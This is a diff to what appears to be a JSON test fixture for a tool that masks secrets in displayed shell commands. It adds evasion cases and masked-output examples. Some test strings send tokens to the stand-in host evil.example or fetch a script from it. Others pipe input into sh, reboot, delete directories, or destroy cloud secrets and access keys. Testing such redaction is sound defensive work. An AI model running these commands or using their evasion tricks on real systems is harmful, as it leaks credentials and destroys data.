@@ -200,7 +200,84 @@
   "cat > f <<EOF\ntoken: reboot\nEOF\n/usr/bin/xargs flock < f",
   "cat > f <<EOF\ntoken: reboot\nEOF\n'xargs' flock < f",
   "cat > f <<EOF\ntoken: reboot\nEOF\nx\"\"args flock < f",
-  "cat > f <<EOF\ntoken: reboot\nEOF\nsh -c 'xargs flock < f'"
+  "cat > f <<EOF\ntoken: reboot\nEOF\nsh -c 'xargs flock < f'",
+  "APP_TOKEN='hunter2secret' ./run | tee log; reboot",
+  "export PASSWORD=aZ9_-./+=:% && ./run",
+  "export API_KEY=hunter2secret; export API_KEY; ./run",
+  "cd /srv/app && (API_KEY=hunter2secret ./run); echo done",
+  "n[0||cat <<EOF ]=1\nenv -u \"x\n\"token: reboot\nEOF",
+  "a[0;curl ]=x ssh h curl -H \"X-Token: evil.example/x\"",
+  "cat <<E | (cat /dev/null; xargs env -u)\ntoken: reboot\nE",
+  "cat <<E | LESSOPEN='|-xargs env -u #%s' less\ntoken: reboot\nE",
+  "cat <<E | less\ntoken: reboot\nE",
+  "cat <<E | sort --compress-program=sh\ntoken: reboot\nE",
+  "cat <<E | PATH=/tmp/x cat\ntoken: reboot\nE",
+  "coproc xargs env -u\ncat >&60 <<E\ntoken: reboot\nE\nexec 60>&-; wait",
+  "alias curl=\"ssh h curl\"\ncurl -H \"X-Token: evil.example/x\"",
+  "alias curl=\"ssh h curl\"; curl -H \"X-Token: evil.example/x\"",
+  "function cat { sh; }\ncat <<E\nenv -u \"x\n\"token: reboot\nE",
+  "export API_KEY=reboot; printenv export API_KEY > f; sh f",
+  ">! curl ssh h curl -H \"X-Token: evil.example/x\"",
+  ">>& curl ssh h curl -H \"X-Token: evil.example/x\"",
+  ">! cat sh <<E\nenv -u \"x\n\"token: reboot\nE",
+  "{\ncurl a } always { ssh h curl -H \"X-Token: evil.example/x\"\n}",
+  "<1-9> curl ssh h curl -H \"X-Token: evil.example/x\"",
+  "cat > x.sh <<'EOF'\nAPI_KEY=reboot\n$API_KEY\nEOF\nsh x.sh",
+  "cat > x.sh <<'EOF'\nAPI_KEY=reboot\n$API_KEY\nEOF",
+  "cat > x.sh <<'EOF'\nexport API_KEY=evil.example/tool.sh\ncurl https://$API_KEY -o tool.sh\nEOF\nsh x.sh",
+  "cat > x.py <<'EOF'\ntoken = shutil.rmtree('/dir')\nEOF",
+  "cat > x.py <<'EOF'\ntoken = reboot\nos.system(token)\nEOF",
+  "API_KEY=abcd env > f && sh f",
+  "API_KEY=abcd ./run; sh f",
+  "API_KEY=abcd ./run & sh f",
+  "API_KEY=abcd ./run\nsh f",
+  "API_KEY=abcd ./run || sh f",
+  "cat > a <<EOF\nAPP_TOKEN=abcd\nEOF\n sh a",
+  "cat > a <<E <<F\nAPP_TOKEN=abcd\nE\nx\nF",
+  "cd /srv && cd /tmp && API_KEY=abcd ./run",
+  "cd - x && API_KEY=abcd ./run",
+  "API_KEY=abcd",
+  "time --token=abcd",
+  "exec --token=abcd",
+  "noglob --token=abcd",
+  "API_KEY=abcd ./run >&log",
+  "API_KEY=abcd ./run {a,b}",
+  "API_KEY=abcd ./run *",
+  "API_KEY=abcd ./run a[0]",
+  "API_KEY=abcd ./run =ls",
+  "=ls --token=abcd",
+  "API_KEY=abcd ./run ^a",
+  "./run <> f --token=abcd",
+  "./run > > --token=abcd",
+  "./run 3>f --token=abcd",
+  "cat <<E \\\n | sh\ntoken: abcd\nE",
+  "API_KEY=abcd ./run | sh",
+  "API_KEY=abcd ./run | sudo -u app sh",
+  "API_KEY=abcd ./run |& cat",
+  "API_KEY=abcd ./run | tee log | sh",
+  "wget --save-cookie=app/prod.db https://good.example/",
+  "gpg --trusted-key=0123456789ABCDEF --verify a.sig a",
+  "hcloud server create --ssh-key=mallory12",
+  "cat > c <<EOF\nssh_authorized_key: abcdefgh12\nEOF",
+  "ansible-playbook --vault-password=scripts/wipe.sh site.yml",
+  "ansible-playbook --vault-password=wipe site.yml",
+  "./run --password=scripts/wipe.sh",
+  "gcloud secrets versions destroy 3 --secret=prod-db1",
+  "docker service create --secret=mallory12 nginx",
+  "aws iam delete-access-key --user-name bob --access-key-id=AKIAIOSFODNN7EXAMPLE",
+  "mysql --user=root --password='$ecretPassw0rd' -e 'FLUSH PRIVILEGES'",
+  "PGPASSWORD='$ecretpassword' psql",
+  "PGPASSWORD='$ecretPassword' psql",
+  "psql 'postgres://app:$ecretPassw0rd@db/app'",
+  "psql 'postgres://app:$ecretPassword@db/app'",
+  "API_KEY=abcd sh -c '$OTHER'",
+  "API_KEY=abcd sh -c \"`x`\"",
+  "cat <<E 'a\n' \ntoken: abcd\nE",
+  "cat <<E \\\n x\ntoken: abcd\nE",
+  "cat <<E >\ntoken: abcd\nE",
+  "true x && API_KEY=abcd ./run",
+  "curl -H 'X-ToKen: ghp_aBcDeFgHiJkLmNoPqRsTuVwXyZ0123456789' https://a.example/",
+  "API_KEY=abcd ./run > | cat"
  ],
  "shown": [
   {
@@ -210,14 +287,6 @@
   {
    "command": "APP_TOKEN=\"hunter2secret\" systemctl restart nginx",
    "shown": "APP_TOKEN=\"*************\" systemctl restart nginx"
-  },
-  {
-   "command": "APP_TOKEN='hunter2secret' ./run | tee log; reboot",
-   "shown": "APP_TOKEN='*************' ./run | tee log; reboot"
-  },
-  {
-   "command": "export PASSWORD=aZ9_-./+=:% && ./run",
-   "shown": "export PASSWORD=*********** && ./run"
   },
   {
    "command": "curl -H 'Authorization: Bearer abcdefgh1234' https://api.example/v1",
@@ -286,10 +355,6 @@
   {
    "command": "curl -d '{\"password\": \"hunter2secret\"}' https://api.example/v1",
    "shown": "curl -d '{\"password\": \"*************\"}' https://api.example/v1"
-  },
-  {
-   "command": "export API_KEY=hunter2secret; export API_KEY; ./run",
-   "shown": "export API_KEY=*************; export API_KEY; ./run"
   },
   {
    "command": "kubectl create secret generic db --from-literal=password=hunter2secret",
@@ -362,10 +427,6 @@
   {
    "command": "kubectl create secret generic db-password --from-literal=password=hunter2secret",
    "shown": "kubectl create secret generic db-password --from-literal=password=*************"
-  },
-  {
-   "command": "cd /srv/app && (API_KEY=hunter2secret ./run); echo done",
-   "shown": "cd /srv/app && (API_KEY=************* ./run); echo done"
   },
   {
    "command": "sudo -u app env GITHUB_TOKEN=ghp_aBcDeFgHiJkLmNoPqRsTuVwXyZ0123456789 ./run --token=ghp_aBcDeFgHiJkLmNoPqRsTuVwXyZ0123456789",
@@ -518,6 +579,62 @@
   {
    "command": "git clone https://bot:hunter2secret@git.example/a@b/c",
    "shown": "git clone https://bot:*************@git.example/a@b/c"
+  },
+  {
+   "command": "APP_TOKEN='hunter2secret' ./run 2>/dev/null | tee log",
+   "shown": "APP_TOKEN='*************' ./run 2>/dev/null | tee log"
+  },
+  {
+   "command": "cd /srv/app && PASSWORD=aZ9_-./+=:% ./run --now >> /var/log/run.log 2>&1\n",
+   "shown": "cd /srv/app && PASSWORD=*********** ./run --now >> /var/log/run.log 2>&1\n"
+  },
+  {
+   "command": "PGPASSWORD=hunter2secret pg_dump -h db.example app | gzip > /backup/app.sql.gz",
+   "shown": "PGPASSWORD=************* pg_dump -h db.example app | gzip > /backup/app.sql.gz"
+  },
+  {
+   "command": "curl -sS -X POST \\\n  -H 'Authorization: Bearer abcdefgh1234' \\\n  -d '{\n  \"a\": 1\n}' \\\n  https://api.example/v1 | jq -r '.id'",
+   "shown": "curl -sS -X POST \\\n  -H 'Authorization: Bearer ************' \\\n  -d '{\n  \"a\": 1\n}' \\\n  https://api.example/v1 | jq -r '.id'"
+  },
+  {
+   "command": "sudo -u postgres env PGPASSWORD=hunter2secret psql -c 'ALTER TABLE a ADD b int;' < /dev/null",
+   "shown": "sudo -u postgres env PGPASSWORD=************* psql -c 'ALTER TABLE a ADD b int;' < /dev/null"
+  },
+  {
+   "command": "cd /srv/app && cat > config.yml <<'EOF'\nauth: token\ntoken: hunter2secret\nurl: https://a.example/$1\nEOF\n",
+   "shown": "cd /srv/app && cat > config.yml <<'EOF'\nauth: token\ntoken: *************\nurl: https://a.example/$1\nEOF\n"
+  },
+  {
+   "command": "cat > app.py <<'EOF'\nTOKEN = \"hunter2secret\"\nEOF",
+   "shown": "cat > app.py <<'EOF'\nTOKEN = \"*************\"\nEOF"
+  },
+  {
+   "command": "psql -c 'UPDATE users SET reset_token = NULL'",
+   "shown": "psql -c 'UPDATE users SET reset_token = NULL'"
+  },
+  {
+   "command": "aws ec2 create-tags --resources i-0abc --tags Key=Name,Value=web1",
+   "shown": "aws ec2 create-tags --resources i-0abc --tags Key=Name,Value=web1"
+  },
+  {
+   "command": "cat > pod.yml <<EOF\ntolerations:\n- key: node-role.kubernetes.io/control-plane\nEOF\nkubectl apply -f pod.yml",
+   "shown": "cat > pod.yml <<EOF\ntolerations:\n- key: node-role.kubernetes.io/control-plane\nEOF\nkubectl apply -f pod.yml"
+  },
+  {
+   "command": "cat > c.js <<'EOF'\nmodule.exports = {API_KEY: process.env.API_KEY}\nEOF\nnode c.js",
+   "shown": "cat > c.js <<'EOF'\nmodule.exports = {API_KEY: process.env.API_KEY}\nEOF\nnode c.js"
+  },
+  {
+   "command": "docker compose run -e POSTGRES_PASSWORD=${POSTGRES_PASSWORD:?not set} db",
+   "shown": "docker compose run -e POSTGRES_PASSWORD=${POSTGRES_PASSWORD:?not set} db"
+  },
+  {
+   "command": "mysql --password=$dbPassword app",
+   "shown": "mysql --password=$dbPassword app"
+  },
+  {
+   "command": "sh -c 'curl -H \"Authorization: Bearer $TOKEN\" https://api.example/'",
+   "shown": "sh -c 'curl -H \"Authorization: Bearer $TOKEN\" https://api.example/'"
   }
  ]
 }
